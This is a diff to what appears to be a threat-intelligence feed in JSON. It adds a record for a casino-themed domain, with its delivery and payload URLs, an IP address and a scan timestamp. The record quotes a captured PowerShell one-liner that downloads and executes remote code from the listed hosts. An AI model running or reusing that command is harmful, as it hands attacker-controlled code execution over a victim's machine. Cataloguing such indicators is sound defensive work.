@@ -2783,5 +2783,31 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxntlacc13iy0omlcqxlfkvk",
     "ScannedAt": "2026-12-14T22:04:11.077000+00:00"
+  },
+  {
+    "UrlDomain": "supremecasinoroll.net",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "108.181.242.139"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxnub60413kf0omlq7hbddlo",
+    "ScannedAt": "2026-12-14T22:24:18.542000+00:00"
   }
 ]
